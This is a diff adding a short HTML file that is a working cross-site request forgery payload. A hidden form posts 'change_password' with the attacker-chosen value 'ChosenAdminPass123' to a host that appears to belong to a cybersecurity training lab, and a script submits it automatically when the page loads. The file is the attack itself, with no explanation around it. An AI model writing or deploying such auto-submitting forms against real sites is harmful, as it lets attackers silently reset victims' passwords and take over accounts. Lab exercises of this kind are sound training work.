@@ -1,0 +1,6 @@
+<form action="http://web.x6v0t3dpqa05k8kr1lon.labs.cyber-ed.space/main.php"
+      method="POST">
+  <input type="hidden" name="action" value="change_password">
+  <input type="hidden" name="new_password" value="ChosenAdminPass123">
+</form>
+<script>document.forms[0].submit()</script>
